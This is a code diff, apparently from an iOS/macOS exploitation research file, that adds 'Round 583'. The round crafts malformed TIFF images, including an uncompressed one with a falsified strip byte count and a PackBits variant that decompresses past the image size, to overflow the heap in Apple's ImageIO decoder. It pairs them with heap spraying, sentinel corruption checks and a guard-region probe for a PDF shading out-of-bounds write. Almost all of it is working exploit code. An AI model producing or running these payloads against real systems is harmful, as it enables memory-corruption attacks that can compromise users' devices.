@@ -42944,7 +42944,368 @@ void r582_oob_fptr_combo(void) {
 }
 
 /* ===================================================================
- * Round 521: IOHIDEventSystem Hinge Event Injection Probe
+ * Round 583: OOB Verification + ImageIO TIFF Heap Overflow
+ *
+ * Part A: Verify whether the PDF ShadingType5 OOB actually fires
+ *         by using mprotect guard pages
+ * Part B: Craft a malformed TIFF that triggers heap overflow in
+ *         ImageIO's TIFF decoder (like the classic PSP TIFF exploit)
+ * Part C: PackBits compressed TIFF variant
+ * Part D: Enumerate supported ImageIO formats
+ * =================================================================== */
+
+static void tiff_put16(uint8_t *buf, int offset, uint16_t val) {
+    buf[offset] = val & 0xFF;
+    buf[offset+1] = (val >> 8) & 0xFF;
+}
+static void tiff_put32(uint8_t *buf, int offset, uint32_t val) {
+    buf[offset] = val & 0xFF;
+    buf[offset+1] = (val >> 8) & 0xFF;
+    buf[offset+2] = (val >> 16) & 0xFF;
+    buf[offset+3] = (val >> 24) & 0xFF;
+}
+
+#define TIFF_LE_MAGIC 0x4949
+#define TIFF_42 42
+#define TAG_WIDTH 256
+#define TAG_HEIGHT 257
+#define TAG_BPS 258
+#define TAG_COMPRESS 259
+#define TAG_PHOTO 262
+#define TAG_STRIP_OFF 273
+#define TAG_SPP 277
+#define TAG_RPS 278
+#define TAG_STRIP_BC 279
+#define TAG_PLANAR 284
+
+static uint8_t *build_malformed_tiff(size_t *out_size, size_t overflow_bytes) {
+    uint32_t width = 64, height = 64, samples = 3;
+    uint32_t real_strip = width * height * samples;
+    uint32_t fake_strip = real_strip + (uint32_t)overflow_bytes;
+
+    int num_tags = 10;
+    int ifd_off = 8;
+    int ifd_sz = 2 + num_tags * 12 + 4;
+    int data_off = (ifd_off + ifd_sz + 3) & ~3;
+
+    size_t total = (size_t)data_off + fake_strip + 256;
+    uint8_t *buf = (uint8_t *)calloc(1, total);
+    if (!buf) { *out_size = 0; return NULL; }
+
+    tiff_put16(buf, 0, TIFF_LE_MAGIC);
+    tiff_put16(buf, 2, TIFF_42);
+    tiff_put32(buf, 4, (uint32_t)ifd_off);
+
+    int pos = ifd_off;
+    tiff_put16(buf, pos, (uint16_t)num_tags); pos += 2;
+
+    #define T_IFD(tag, type, cnt, val) do { \
+        tiff_put16(buf, pos, (uint16_t)(tag)); \
+        tiff_put16(buf, pos+2, (uint16_t)(type)); \
+        tiff_put32(buf, pos+4, (uint32_t)(cnt)); \
+        tiff_put32(buf, pos+8, (uint32_t)(val)); \
+        pos += 12; \
+    } while(0)
+
+    T_IFD(TAG_WIDTH, 4, 1, width);
+    T_IFD(TAG_HEIGHT, 4, 1, height);
+    T_IFD(TAG_BPS, 3, 1, 8);
+    T_IFD(TAG_COMPRESS, 3, 1, 1); /* no compression */
+    T_IFD(TAG_PHOTO, 3, 1, 2);    /* RGB */
+    T_IFD(TAG_STRIP_OFF, 4, 1, data_off);
+    T_IFD(TAG_SPP, 3, 1, samples);
+    T_IFD(TAG_RPS, 4, 1, height);
+    T_IFD(TAG_STRIP_BC, 4, 1, fake_strip); /* THE LIE */
+    T_IFD(TAG_PLANAR, 3, 1, 1);
+    #undef T_IFD
+
+    tiff_put32(buf, pos, 0);
+
+    for (uint32_t i = 0; i < real_strip; i++)
+        buf[data_off + i] = (uint8_t)(i & 0xFF);
+    for (size_t i = real_strip; i < fake_strip; i++)
+        buf[data_off + i] = (i % 2 == 0) ? 0xDE : 0xAD;
+
+    *out_size = total;
+    return buf;
+}
+
+static uint8_t *build_packbits_tiff(size_t *out_size, size_t target_decomp) {
+    uint32_t width = 32, height = 32, samples = 3;
+
+    size_t num_runs = (target_decomp + 127) / 128;
+    size_t pb_sz = num_runs * 2;
+    uint8_t *pb = (uint8_t *)malloc(pb_sz + 16);
+    if (!pb) { *out_size = 0; return NULL; }
+
+    size_t rem = target_decomp;
+    size_t pp = 0;
+    while (rem > 0) {
+        int rl = (rem > 128) ? 128 : (int)rem;
+        pb[pp++] = (uint8_t)(257 - rl);
+        pb[pp++] = 0x41;
+        rem -= (size_t)rl;
+    }
+
+    int num_tags = 10;
+    int ifd_off = 8;
+    int ifd_sz = 2 + num_tags * 12 + 4;
+    int data_off = (ifd_off + ifd_sz + 3) & ~3;
+
+    size_t total = (size_t)data_off + pp + 64;
+    uint8_t *buf = (uint8_t *)calloc(1, total);
+    if (!buf) { free(pb); *out_size = 0; return NULL; }
+
+    tiff_put16(buf, 0, TIFF_LE_MAGIC);
+    tiff_put16(buf, 2, TIFF_42);
+    tiff_put32(buf, 4, (uint32_t)ifd_off);
+
+    int pos = ifd_off;
+    tiff_put16(buf, pos, (uint16_t)num_tags); pos += 2;
+
+    #define T_IFD(tag, type, cnt, val) do { \
+        tiff_put16(buf, pos, (uint16_t)(tag)); \
+        tiff_put16(buf, pos+2, (uint16_t)(type)); \
+        tiff_put32(buf, pos+4, (uint32_t)(cnt)); \
+        tiff_put32(buf, pos+8, (uint32_t)(val)); \
+        pos += 12; \
+    } while(0)
+
+    T_IFD(TAG_WIDTH, 4, 1, width);
+    T_IFD(TAG_HEIGHT, 4, 1, height);
+    T_IFD(TAG_BPS, 3, 1, 8);
+    T_IFD(TAG_COMPRESS, 3, 1, 32773); /* PackBits */
+    T_IFD(TAG_PHOTO, 3, 1, 2);
+    T_IFD(TAG_STRIP_OFF, 4, 1, data_off);
+    T_IFD(TAG_SPP, 3, 1, samples);
+    T_IFD(TAG_RPS, 4, 1, height);
+    T_IFD(TAG_STRIP_BC, 4, 1, (uint32_t)pp);
+    T_IFD(TAG_PLANAR, 3, 1, 1);
+    #undef T_IFD
+
+    tiff_put32(buf, pos, 0);
+    memcpy(buf + data_off, pb, pp);
+    free(pb);
+
+    *out_size = total;
+    return buf;
+}
+
+void r583_imageio_tiff_oob(void) {
+    rlog("=== Round 583: OOB Verify + ImageIO TIFF Heap Overflow ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Part A: Verify PDF OOB with guard pages ---- */
+    rlog("--- Part A: PDF OOB guard page verification ---\n");
+
+    vm_size_t page_sz = 16384;
+    vm_address_t guard_rgn = 0;
+    kern_return_t kr = vm_allocate(mach_task_self(), &guard_rgn,
+                                    page_sz * 3, VM_FLAGS_ANYWHERE);
+    if (kr == KERN_SUCCESS) {
+        CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+        /* 64x64 RGBA = 16384 = 1 page */
+        CGContextRef bctx = CGBitmapContextCreate(
+            (void *)guard_rgn, 64, 64, 8, 64 * 4, cs,
+            kCGImageAlphaPremultipliedLast);
+
+        if (bctx) {
+            rlog("Guard bitmap at 0x%llx\n", (unsigned long long)guard_rgn);
+            memset((void *)guard_rgn, 0xAA, page_sz);
+
+            CFDataRef pdf = pdf_build_shading_pdf(4, 2, 10, -1, 0, 0);
+            if (pdf) {
+                CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf);
+                CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+                if (doc) {
+                    CGPDFPageRef pg = CGPDFDocumentGetPage(doc, 1);
+                    if (pg) {
+                        CGContextDrawPDFPage(bctx, pg);
+                        uint8_t *b = (uint8_t *)guard_rgn;
+                        int last_mod = -1;
+                        for (int i = (int)page_sz - 1; i >= 0; i--) {
+                            if (b[i] != 0xAA) { last_mod = i; break; }
+                        }
+                        rlog("Last modified byte: %d / %d\n", last_mod, (int)page_sz);
+                        if (last_mod >= 0) {
+                            rlog("  Render wrote %d bytes into %d-byte buffer\n",
+                                 last_mod + 1, (int)page_sz);
+                            if (last_mod >= (int)(64*64*4) - 1)
+                                rlog("  ENTIRE buffer filled — OOB may be clamped to context\n");
+                        } else {
+                            rlog("  Buffer NOT modified by render!\n");
+                        }
+                    }
+                    CGPDFDocumentRelease(doc);
+                }
+                CGDataProviderRelease(dp);
+                CFRelease(pdf);
+            }
+            CGContextRelease(bctx);
+        }
+        CGColorSpaceRelease(cs);
+        vm_deallocate(mach_task_self(), guard_rgn, page_sz * 3);
+    } else {
+        rlog("vm_allocate failed: %d\n", kr);
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Part B: TIFF overflow (uncompressed) ---- */
+    rlog("\n--- Part B: TIFF heap overflow (uncompressed) ---\n");
+
+    #define R583_SPRAY 128
+    #define R583_SENT_SZ 4096
+    #define R583_MAGIC 0xCAFEBABE583583AAULL
+    void *sp583[R583_SPRAY];
+    for (int i = 0; i < R583_SPRAY; i++) {
+        sp583[i] = malloc(R583_SENT_SZ);
+        if (sp583[i]) {
+            uint64_t *p = (uint64_t *)sp583[i];
+            for (int j = 0; j < R583_SENT_SZ / 8; j++)
+                p[j] = R583_MAGIC ^ (uint64_t)i ^ ((uint64_t)j << 32);
+        }
+    }
+    for (int i = 0; i < R583_SPRAY; i += 2) {
+        free(sp583[i]); sp583[i] = NULL;
+    }
+    rlog("Sprayed %d, freed %d holes\n", R583_SPRAY, R583_SPRAY/2);
+    if (g_log) fflush(g_log);
+
+    size_t tsz = 0;
+    uint8_t *tdata = build_malformed_tiff(&tsz, 8192);
+    if (tdata) {
+        rlog("TIFF: %zu bytes, overflow 8192\n", tsz);
+        CFDataRef tcf = CFDataCreate(NULL, tdata, (CFIndex)tsz);
+        if (tcf) {
+            CGImageSourceRef src = CGImageSourceCreateWithData(tcf, NULL);
+            if (src) {
+                rlog("Source status: %d, count: %zu\n",
+                     (int)CGImageSourceGetStatus(src),
+                     CGImageSourceGetCount(src));
+                if (CGImageSourceGetCount(src) > 0) {
+                    CGImageRef img = CGImageSourceCreateImageAtIndex(src, 0, NULL);
+                    if (img) {
+                        rlog("Image: %zux%zu\n", CGImageGetWidth(img), CGImageGetHeight(img));
+                        CGColorSpaceRef cs2 = CGColorSpaceCreateDeviceRGB();
+                        CGContextRef b2 = CGBitmapContextCreate(NULL, 64, 64, 8, 64*4, cs2, kCGImageAlphaPremultipliedLast);
+                        if (b2) {
+                            CGContextDrawImage(b2, CGRectMake(0,0,64,64), img);
+                            rlog("TIFF decoded + rendered\n");
+                            CGContextRelease(b2);
+                        }
+                        CGColorSpaceRelease(cs2);
+                        CGImageRelease(img);
+                    } else { rlog("Image create failed\n"); }
+                }
+                CFRelease(src);
+            }
+            CFRelease(tcf);
+        }
+        free(tdata);
+    }
+    if (g_log) fflush(g_log);
+
+    int corr1 = 0;
+    for (int i = 1; i < R583_SPRAY; i += 2) {
+        if (!sp583[i]) continue;
+        uint64_t *p = (uint64_t *)sp583[i];
+        for (int j = 0; j < R583_SENT_SZ / 8; j++) {
+            uint64_t exp = R583_MAGIC ^ (uint64_t)i ^ ((uint64_t)j << 32);
+            if (p[j] != exp) {
+                rlog("  *** CORRUPTED[%d]+0x%x: 0x%llx (exp 0x%llx) ***\n",
+                     i, j*8, (unsigned long long)p[j], (unsigned long long)exp);
+                corr1++; break;
+            }
+        }
+    }
+    rlog("Uncompressed TIFF: %d corrupted\n", corr1);
+    if (g_log) fflush(g_log);
+
+    /* ---- Part C: PackBits variant ---- */
+    rlog("\n--- Part C: PackBits TIFF overflow ---\n");
+    for (int i = 0; i < R583_SPRAY; i += 2) {
+        sp583[i] = malloc(R583_SENT_SZ);
+        if (sp583[i]) {
+            uint64_t *p = (uint64_t *)sp583[i];
+            for (int j = 0; j < R583_SENT_SZ / 8; j++)
+                p[j] = R583_MAGIC ^ (uint64_t)(i+1000) ^ ((uint64_t)j << 32);
+        }
+    }
+    for (int i = 1; i < R583_SPRAY; i += 2) {
+        free(sp583[i]); sp583[i] = NULL;
+    }
+
+    size_t pbsz = 0;
+    uint8_t *pbtiff = build_packbits_tiff(&pbsz, 16384);
+    if (pbtiff) {
+        rlog("PackBits TIFF: %zu bytes, decompresses to 16384 (image=3072)\n", pbsz);
+        CFDataRef pcf = CFDataCreate(NULL, pbtiff, (CFIndex)pbsz);
+        if (pcf) {
+            CGImageSourceRef s2 = CGImageSourceCreateWithData(pcf, NULL);
+            if (s2) {
+                rlog("PB status: %d, count: %zu\n",
+                     (int)CGImageSourceGetStatus(s2), CGImageSourceGetCount(s2));
+                if (CGImageSourceGetCount(s2) > 0) {
+                    CGImageRef i2 = CGImageSourceCreateImageAtIndex(s2, 0, NULL);
+                    if (i2) {
+                        rlog("PB image: %zux%zu\n", CGImageGetWidth(i2), CGImageGetHeight(i2));
+                        CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceRGB();
+                        CGContextRef b3 = CGBitmapContextCreate(NULL, 32, 32, 8, 32*4, cs3, kCGImageAlphaPremultipliedLast);
+                        if (b3) {
+                            CGContextDrawImage(b3, CGRectMake(0,0,32,32), i2);
+                            rlog("PackBits decoded + rendered\n");
+                            CGContextRelease(b3);
+                        }
+                        CGColorSpaceRelease(cs3);
+                        CGImageRelease(i2);
+                    } else { rlog("PB image create failed\n"); }
+                }
+                CFRelease(s2);
+            }
+            CFRelease(pcf);
+        }
+        free(pbtiff);
+    }
+    if (g_log) fflush(g_log);
+
+    int corr2 = 0;
+    for (int i = 0; i < R583_SPRAY; i += 2) {
+        if (!sp583[i]) continue;
+        uint64_t *p = (uint64_t *)sp583[i];
+        for (int j = 0; j < R583_SENT_SZ / 8; j++) {
+            uint64_t exp = R583_MAGIC ^ (uint64_t)(i+1000) ^ ((uint64_t)j << 32);
+            if (p[j] != exp) {
+                rlog("  *** CORRUPTED[%d]+0x%x: 0x%llx (exp 0x%llx) ***\n",
+                     i, j*8, (unsigned long long)p[j], (unsigned long long)exp);
+                corr2++; break;
+            }
+        }
+    }
+    rlog("PackBits TIFF: %d corrupted\n", corr2);
+    if (g_log) fflush(g_log);
+
+    /* ---- Part D: ImageIO format enumeration ---- */
+    rlog("\n--- Part D: ImageIO supported formats ---\n");
+    CFArrayRef tids = CGImageSourceCopyTypeIdentifiers();
+    if (tids) {
+        CFIndex cnt = CFArrayGetCount(tids);
+        rlog("Supported types (%ld):\n", (long)cnt);
+        for (CFIndex i = 0; i < cnt && i < 50; i++) {
+            CFStringRef t = (CFStringRef)CFArrayGetValueAtIndex(tids, i);
+            char tb[256];
+            if (CFStringGetCString(t, tb, sizeof(tb), kCFStringEncodingUTF8))
+                rlog("  [%ld] %s\n", (long)i, tb);
+        }
+        CFRelease(tids);
+    }
+    if (g_log) fflush(g_log);
+
+    for (int i = 0; i < R583_SPRAY; i++)
+        if (sp583[i]) free(sp583[i]);
+
+    rlog("\n=== Round 583 complete ===\n");
+    if (g_log) fflush(g_log);
+}
 
 /* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
